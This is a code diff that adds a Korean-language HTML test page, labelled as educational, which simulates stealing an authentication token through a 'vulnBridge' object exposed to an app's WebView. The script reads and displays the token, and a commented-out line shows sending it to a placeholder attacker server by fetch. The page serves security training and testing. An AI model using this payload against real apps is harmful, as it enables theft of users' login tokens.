@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html lang="ko">
+    <head>
+        <meta charset="UTF-8">
+        <title>공격 시나리오 테스트 페이지 (학습용)</title>
+    </head>
+    <body>
+        <h1>이 페이지는 학습용 공격 시나리오 테스트를 위한 것입니다.</h1>
+        <p id="result">토큰 탈취 시도 중...</p>
+        
+        <script>
+            // 이 스크립트는 앱의 WebView에 노출된 vulnBridge 객체를 통해
+            // 인증 토큰을 읽어오려는 시도를 시뮬레이션한다.
+            // 실제 공격이라면 이 값을 attacker 서버로 전송(fetch/img 태그 등)하게 된다.
+            try {
+                if (typeof vulnBridge !== "undefined") {
+                    var stolenToken = vulnBridge.getToken();
+                    document.getElementById("result").innerText = "탈취된 토큰: " + stolenToken;
+                    
+                    // 실제 공격 시나리오 예시 (학습 환경에서만 주석 해제):
+                    // fetch("http://ATTACKER_SERVER/steal?token=" + encodeURIComponenet(stolenToken));
+                } else {
+                    document.getElementById("result").innerText = "vulnBridge가 노출되어 있지 않습니다.";
+                }
+            } catch (e) {
+                document.getElementById("result").innerText = "오류: " + e;
+            }
+        </script>
+
+    </body>
